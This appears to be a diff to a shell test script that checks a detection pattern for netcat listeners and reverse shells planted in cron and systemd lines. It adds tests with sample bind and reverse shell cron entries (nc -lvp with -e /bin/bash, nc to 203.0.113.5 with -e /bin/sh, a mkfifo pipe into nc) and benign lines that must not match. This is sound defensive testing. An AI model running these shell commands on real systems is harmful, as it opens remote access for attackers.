@@ -19,4 +19,17 @@ eq "wait loop: until nc -z db-live 5432" no "$(m "ExecStartPre=/bin/sh -c 'until
 eq "wait loop: nc -z -w 2 cache-lb 6379" no "$(m 'ExecStartPre=/usr/bin/nc -z -w 2 cache-lb 6379')"
 eq "wait loop: until </dev/tcp/db/5432" no "$(m "ExecStartPre=/bin/bash -c 'until </dev/tcp/db/5432; do sleep 1; done'")"
 eq "socat as a client to a unix socket" no "$(m 'socat - UNIX-CONNECT:/run/app.sock')"
+eq "ssh -i KEY (a backup over ssh)" no "$(m 'ExecStart=/usr/bin/rsync -a -e "ssh -i /root/.ssh/k" /srv/ b.example.invalid:/srv/')"
+eq "wget -nc -r -l 2 (a mirror job)" no "$(m 'wget -nc -r -l 2 http://files.example.invalid/')"
+eq "sh -i" yes "$(m '/bin/sh -i')"
+# NC_CRON: cron lines of this kind are removed.
+eval "$(grep -E "^NC_CRON=" "$REPO/100-persistence.sh")"
+c() { grep -Eq "$NC_CRON" <<<"$1" && echo yes || echo no; }
+eq "cron: nc -lvp" yes "$(c '* * * * * root /bin/nc -lvp 4444 -e /bin/bash')"
+eq "cron: nc host port -e" yes "$(c '*/5 * * * * nc.traditional 203.0.113.5 9001 -e /bin/sh')"
+eq "cron: mkfifo pipe into nc -l" yes "$(c '@reboot cat /tmp/f|/bin/sh -i 2>&1|nc -l 1234 >/tmp/f')"
+eq "cron: nc -k -l" yes "$(c '@reboot root nc -k -l 7612')"
+eq "cron: wget -nc -l 2 (a mirror job) stays" no "$(c '15 3 * * * root wget -nc -r -l 2 http://files.example.invalid/')"
+eq "cron: nc -z and then ls -l stays" no "$(c '0 * * * * nc -z db 5432 && ls -l /srv')"
+eq "cron: a commented line stays" no "$(c '# * * * * * nc -l 4444')"
 echo "listen-re: $pass passed, $fail failed"; (( fail == 0 ))
